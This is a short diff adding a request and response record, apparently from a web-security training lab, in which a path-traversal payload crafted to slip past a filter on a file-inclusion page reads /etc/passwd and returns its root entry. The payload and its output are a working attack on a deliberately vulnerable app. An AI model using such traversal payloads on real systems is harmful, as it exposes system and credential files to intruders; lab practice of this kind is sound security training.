@@ -1,0 +1,5 @@
+REQUEST:  GET /vulnerabilities/fi/?page=....//....//....//....//....//etc/passwd
+Cookie:   PHPSESSID=…; security=medium
+
+RESPONSE (verbatim excerpt):
+root:x:0:0:root:/root:/bin/bash
